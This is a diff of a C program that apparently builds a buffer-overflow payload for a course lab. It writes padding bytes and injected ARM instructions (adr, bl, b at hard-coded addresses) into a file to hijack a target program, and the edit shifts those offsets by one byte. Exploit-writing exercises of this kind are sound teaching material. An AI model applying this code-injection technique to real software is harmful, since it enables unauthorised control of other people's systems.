@@ -21,21 +21,18 @@ int main() {
 
     fwrite(&name, sizeof(char), sizeof name, psFile);
     fwrite(&grade, sizeof(char), sizeof grade, psFile);
-
-    for (buffer = 13; buffer < 20; buffer++) {
-        fputc(0x41, psFile);
-    }
+    fputc('A', psFile);
     
-    adrCode = MiniAssembler_adr(0, 0x420065, 0x420077);
+    adrCode = MiniAssembler_adr(0, 0x420065, 0x420078);
     fwrite(&adrCode, sizeof(unsigned int), 1, psFile);
 
-    branchlinkCode = MiniAssembler_bl(0x400670, 0x42007b);
+    branchlinkCode = MiniAssembler_bl(0x400670, 0x42007c);
     fwrite(&branchlinkCode, sizeof(unsigned int), 1, psFile);
 
-    branchCode = MiniAssembler_b(0x4008b0, 0x42007f);
+    branchCode = MiniAssembler_b(0x4008b0, 0x420080);
     fwrite(&branchCode, sizeof(unsigned int), 1, psFile);
 
-    for (buffer = 43; buffer < 48; buffer++) {
+    for (buffer = 44; buffer < 48; buffer++) {
         fputc('A', psFile);
     }
 
